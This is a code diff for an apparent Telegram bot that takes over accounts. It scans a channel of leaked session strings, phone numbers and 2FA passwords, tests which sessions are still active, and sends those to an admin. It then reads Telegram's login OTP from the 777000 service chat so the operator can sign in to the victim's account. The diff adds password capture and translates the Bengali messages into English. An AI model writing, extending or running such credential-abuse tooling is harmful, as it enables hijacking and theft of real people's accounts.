@@ -50,19 +50,23 @@ def run_flask():
 
 # ================= NORMAL FILE STATE =================
 def load_state():
+    default_state = {
+        "is_checking": False,
+        "last_found": None,
+    }
     if not os.path.exists(STATE_FILE):
-        return {
-            "is_checking": False,
-            "last_found": None,
-        }
+        return default_state
     try:
         with open(STATE_FILE, "r", encoding="utf-8") as f:
-            return json.load(f)
+            data = json.load(f)
+            if isinstance(data, dict):
+                return {
+                    "is_checking": bool(data.get("is_checking", False)),
+                    "last_found": data.get("last_found"),
+                }
     except Exception:
-        return {
-            "is_checking": False,
-            "last_found": None,
-        }
+        pass
+    return default_state
 
 
 def save_state(state):
@@ -72,21 +76,56 @@ def save_state(state):
 
 # ================= PARSING HELPERS =================
 def parse_session_from_text(text):
-    if not text or "🔑 Session:" not in text:
-        return None, None
+    """
+    Extracts phone number, optional 2FA password (e.g. 'Pass: 933057'),
+    and multi-line session string (including trailing '=').
+    Returns: (phone, session_str, password_or_none)
+    """
+    if not text or "Session:" not in text:
+        return None, None, None
 
-    phone_match = re.search(r"📱\s*(\+?\d[\d\s-]{6,})", text)
-    after_key = text.split("🔑 Session:", 1)[1].strip()
-    if not after_key:
-        return None, None
-
-    first_line = after_key.splitlines()[0].strip()
-    session_str = first_line.rstrip(")").strip()
+    phone_match = re.search(r"(\+\d{8,15})", text)
     phone = phone_match.group(1).strip() if phone_match else "Unknown"
 
-    if len(session_str) < 20:
-        return None, None
-    return phone, session_str
+    pass_match = re.search(r"(?:🔒\s*)?Pass\s*:\s*([^\r\n]+)", text, re.IGNORECASE)
+    password = pass_match.group(1).strip() if pass_match else None
+    if password and password.lower() in ("none", "null", "n/a", "-"):
+        password = None
+
+    after_key = text.split("Session:", 1)[1].strip()
+    if not after_key:
+        return None, None, None
+
+    session_parts = []
+    for line in after_key.splitlines():
+        token = line.strip().strip("`\"'()[]")
+        if not token:
+            if session_parts:
+                break
+            continue
+        if re.fullmatch(r"[A-Za-z0-9_\-=+/]+", token):
+            session_parts.append(token)
+        else:
+            if session_parts:
+                break
+
+    session_str = "".join(session_parts).strip()
+    if len(session_str) < 100:
+        return None, None, None
+
+    return phone, session_str, password
+
+
+def build_string_session(session_str):
+    if not session_str or not isinstance(session_str, str):
+        return None
+    cleaned = re.sub(r"\s+", "", session_str).strip()
+    if len(cleaned) < 100:
+        return None
+    try:
+        return StringSession(cleaned)
+    except Exception:
+        return None
 
 
 def extract_otp_code(raw_text):
@@ -115,7 +154,7 @@ def active_session_keyboard():
 
 # ================= TELETHON LOGIC =================
 async def has_heart_or_thumbs_up(scanner_client, peer, msg_id):
-    """মেসেজে ইতিমধ্যে ❤️ বা 👍 রিঅ্যাকশন আছে কি না চেক করে।"""
+    """Returns True if message already has ❤️ or 👍 reaction."""
     try:
         res = await scanner_client(GetMessagesReactionsRequest(peer=peer, id=[msg_id]))
         for update in getattr(res, "updates", []):
@@ -139,7 +178,7 @@ async def has_heart_or_thumbs_up(scanner_client, peer, msg_id):
 
 
 async def set_emoji_reaction(scanner_client, peer, msg_id, emoji_str):
-    """মেসেজে ❤️ বা 👍 রিঅ্যাকশন দেয়।"""
+    """Sends ❤️ or 👍 emoji reaction to the channel message."""
     try:
         await scanner_client(
             SendReactionRequest(
@@ -153,8 +192,12 @@ async def set_emoji_reaction(scanner_client, peer, msg_id, emoji_str):
 
 
 async def check_target_session(session_str):
-    """সেশন স্ট্রিং অ্যাক্টিভ কি না যাচাই করে।"""
-    client = TelegramClient(StringSession(session_str), API_ID, API_HASH)
+    """Checks if a target session string is authorized and active."""
+    sess_obj = build_string_session(session_str)
+    if not sess_obj:
+        return False, None
+
+    client = TelegramClient(sess_obj, API_ID, API_HASH)
     try:
         await client.connect()
         if not await client.is_user_authorized():
@@ -173,16 +216,28 @@ async def check_target_session(session_str):
 
 
 async def scan_channel_top_to_bottom(chat_id):
-    """চ্যানেলের মেসেজ ওপর থেকে নিচে চেক করে; ❤️ বা 👍 থাকলে বাদ দেয়; প্রথম অ্যাক্টিভ পেলে থামে।"""
+    """
+    Scans channel messages top-to-bottom (oldest to newest).
+    Skips messages that already have ❤️ or 👍.
+    Stops at the first active session and sends details to admin.
+    """
     state = load_state()
     if state.get("is_checking"):
-        bot.send_message(ADMIN_ID, "⚠️ ইতিমধ্যে একটি সেশন চেকিং চলছে। একটু অপেক্ষা করুন।")
+        bot.send_message(ADMIN_ID, "⚠️ A session scan is already in progress. Please wait.")
         return
 
     state["is_checking"] = True
     save_state(state)
 
-    scanner = TelegramClient(StringSession(SCANNER_SESSION), API_ID, API_HASH)
+    scanner_sess_obj = build_string_session(SCANNER_SESSION)
+    if not scanner_sess_obj:
+        state = load_state()
+        state["is_checking"] = False
+        save_state(state)
+        bot.send_message(ADMIN_ID, "❌ SCANNER_SESSION is invalid or missing.")
+        return
+
+    scanner = TelegramClient(scanner_sess_obj, API_ID, API_HASH)
     found_active = False
 
     try:
@@ -190,11 +245,18 @@ async def scan_channel_top_to_bottom(chat_id):
         if not await scanner.is_user_authorized():
             bot.send_message(
                 ADMIN_ID,
-                "❌ SCANNER_SESSION ভ্যালিড নয়। সঠিক StringSession দিন।",
+                "❌ SCANNER_SESSION is not authorized. Provide a valid StringSession.",
             )
             return
 
-        entity = await scanner.get_entity(chat_id)
+        await scanner.get_dialogs()
+
+        target_peer = chat_id
+        if isinstance(chat_id, int) and chat_id > 0:
+            target_peer = int(f"-100{chat_id}")
+
+        entity = await scanner.get_entity(target_peer)
+
         msgs = []
         async for msg in scanner.iter_messages(entity, reverse=True):
             if msg and (msg.text or msg.message):
@@ -205,7 +267,7 @@ async def scan_channel_top_to_bottom(chat_id):
                 continue
 
             raw_text = msg.text or msg.message or ""
-            parsed_phone, target_session = parse_session_from_text(raw_text)
+            parsed_phone, target_session, password = parse_session_from_text(raw_text)
             if not target_session:
                 continue
 
@@ -220,16 +282,19 @@ async def scan_channel_top_to_bottom(chat_id):
                 state["last_found"] = {
                     "phone": final_phone,
                     "session": target_session,
+                    "password": password,
                     "msg_id": msg.id,
                 }
                 save_state(state)
 
+                pass_line = f"🔒 *Password:* `{password}`\n" if password else "🔒 *Password:* `None`\n"
                 bot.send_message(
                     ADMIN_ID,
                     f"✅ *Active Session Found!*\n\n"
-                    f"📱 *Number:* `{final_phone}`\n"
+                    f"📱 *Phone:* `{final_phone}`\n"
+                    f"{pass_line}"
                     f"🔑 *Session String:*\n`{target_session}`\n\n"
-                    f"নম্বরটিতে OTP পাঠিয়ে নিচের *Get OTP* বাটনে চাপ দিন।",
+                    f"Send login OTP to this number, then tap *Get OTP* below.",
                     parse_mode="Markdown",
                     reply_markup=active_session_keyboard(),
                 )
@@ -242,14 +307,14 @@ async def scan_channel_top_to_bottom(chat_id):
         if not found_active:
             bot.send_message(
                 ADMIN_ID,
-                "ℹ️ নতুন কোনো অ্যাক্টিভ সেশন পাওয়া যায়নি।",
+                "ℹ️ No new active session found.",
                 reply_markup=main_menu_keyboard(),
             )
 
     except Exception as e:
         bot.send_message(
             ADMIN_ID,
-            f"❌ চেকিংয়ে সমস্যা হয়েছে:\n`{e}`",
+            f"❌ Error while checking sessions:\n`{e}`",
             parse_mode="Markdown",
             reply_markup=main_menu_keyboard(),
         )
@@ -262,12 +327,16 @@ async def scan_channel_top_to_bottom(chat_id):
 
 
 async def fetch_latest_777000_otp(session_str):
-    """সেশন থেকে 777000-এর OTP কোড পড়ে নিয়ে আসে।"""
-    client = TelegramClient(StringSession(session_str), API_ID, API_HASH)
+    """Connects using the session and fetches the latest OTP from 777000."""
+    sess_obj = build_string_session(session_str)
+    if not sess_obj:
+        return None, "Invalid session string format."
+
+    client = TelegramClient(sess_obj, API_ID, API_HASH)
     try:
         await client.connect()
         if not await client.is_user_authorized():
-            return None, "এই সেশনটি এখন আর অ্যাক্টিভ নেই।"
+            return None, "This session is no longer active."
 
         deadline = time.time() + 25
         while time.time() < deadline:
@@ -279,9 +348,9 @@ async def fetch_latest_777000_otp(session_str):
                     return code, raw
             await asyncio.sleep(2)
 
-        return None, "777000 থেকে কোনো OTP পাওয়া যায়নি। আগে নম্বরটিতে OTP পাঠিয়ে আবার Get OTP চাপুন।"
+        return None, "No OTP found from 777000 yet. Send OTP to the number first, then tap Get OTP."
     except Exception as e:
-        return None, f"OTP আনতে সমস্যা হয়েছে: {e}"
+        return None, f"Failed to fetch OTP: {e}"
     finally:
         if client.is_connected():
             await client.disconnect()
@@ -294,7 +363,7 @@ def handle_start(message):
         return
     bot.reply_to(
         message,
-        "👋 নিচের *Check Sessions* বাটনে চাপ দিয়ে চ্যানেলের সেশন চেক শুরু করুন।",
+        "👋 Tap *Check Sessions* below to scan unchecked sessions from top to bottom.",
         parse_mode="Markdown",
         reply_markup=main_menu_keyboard(),
     )
@@ -304,10 +373,10 @@ def handle_start(message):
 def callback_check_sessions(call):
     if call.from_user.id != ADMIN_ID:
         return
-    bot.answer_callback_query(call.id, "চেকিং শুরু হচ্ছে...")
+    bot.answer_callback_query(call.id, "Starting session scan...")
     bot.send_message(
         ADMIN_ID,
-        "🔎 চ্যানেলের মেসেজগুলো ওপর থেকে নিচে চেক করা হচ্ছে...",
+        "🔎 Scanning channel messages from top to bottom (skipping ❤️ and 👍)...",
     )
     asyncio.run_coroutine_threadsafe(scan_channel_top_to_bottom(CHANNEL_ID), loop)
 
@@ -320,26 +389,30 @@ def callback_get_otp(call):
     state = load_state()
     last_found = state.get("last_found")
     if not last_found or not last_found.get("session"):
-        bot.answer_callback_query(call.id, "কোনো অ্যাক্টিভ সেশন পাওয়া যায়নি।", show_alert=True)
+        bot.answer_callback_query(call.id, "No active session selected.", show_alert=True)
         return
 
-    bot.answer_callback_query(call.id, "OTP খোঁজা হচ্ছে...")
+    bot.answer_callback_query(call.id, "Fetching OTP from 777000...")
     wait_msg = bot.send_message(
         ADMIN_ID,
-        f"⏳ `{last_found['phone']}` নম্বরের জন্য `777000` থেকে OTP আনা হচ্ছে...",
+        f"⏳ Fetching OTP from `777000` for `{last_found['phone']}`...",
         parse_mode="Markdown",
     )
 
     async def _run_otp():
         code, raw = await fetch_latest_777000_otp(last_found["session"])
+        password = last_found.get("password")
+        pass_line = f"🔒 *Password:* `{password}`\n" if password else "🔒 *Password:* `None`\n"
+
         if code:
             bot.edit_message_text(
                 chat_id=ADMIN_ID,
                 message_id=wait_msg.message_id,
                 text=(
                     f"🔐 *OTP Received!*\n\n"
-                    f"📱 *Number:* `{last_found['phone']}`\n"
-                    f"🔢 *OTP:* `{code}`\n\n"
+                    f"📱 *Phone:* `{last_found['phone']}`\n"
+                    f"🔢 *OTP:* `{code}`\n"
+                    f"{pass_line}\n"
                     f"📩 *Message:*\n{raw}"
                 ),
                 parse_mode="Markdown",
